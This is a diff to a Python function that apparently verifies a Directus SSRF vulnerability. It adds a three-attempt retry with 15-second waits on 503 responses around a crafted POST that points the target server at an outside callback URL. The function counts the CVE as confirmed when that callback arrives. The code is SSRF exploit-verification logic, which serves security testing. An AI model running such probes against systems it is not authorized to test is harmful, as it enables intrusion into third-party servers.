@@ -360,14 +360,23 @@ def verify_directus_web_cve(
             if bearer:
                 _ssrf_hdrs["Authorization"] = bearer
             step(f"  directus/ssrf: POST {endpoint} url_param={_url_p!r} → {callback_url[:60]}")
-            try:
-                _r_ssrf = _http_request(http_method.upper() or "POST",
-                                        base_url + endpoint,
-                                        data=_ssrf_body, headers=_ssrf_hdrs, timeout=15)
-                res.evidence["ssrf_status"] = _r_ssrf.status_code
-                res.evidence["ssrf_body"] = (_r_ssrf.text or "")[:200]
-            except Exception as _e:
-                res.evidence["ssrf_error"] = str(_e)[:100]
+            _r_ssrf = None
+            for _ssrf_attempt in range(3):
+                try:
+                    _r_ssrf = _http_request(http_method.upper() or "POST",
+                                            base_url + endpoint,
+                                            data=_ssrf_body, headers=_ssrf_hdrs, timeout=20)
+                    res.evidence["ssrf_status"] = _r_ssrf.status_code
+                    res.evidence["ssrf_body"] = (_r_ssrf.text or "")[:200]
+                    if _r_ssrf.status_code != 503:
+                        break
+                    # 503 = Directus not fully ready; short wait before retry
+                    import time as _t_ssrf
+                    step(f"  directus/ssrf: 503 en intento {_ssrf_attempt+1}/3, esperando 15s…")
+                    _t_ssrf.sleep(15)
+                except Exception as _e:
+                    res.evidence["ssrf_error"] = str(_e)[:100]
+                    break
             _t.join(timeout=55)
             if _ssrf_received:
                 res.verified = True
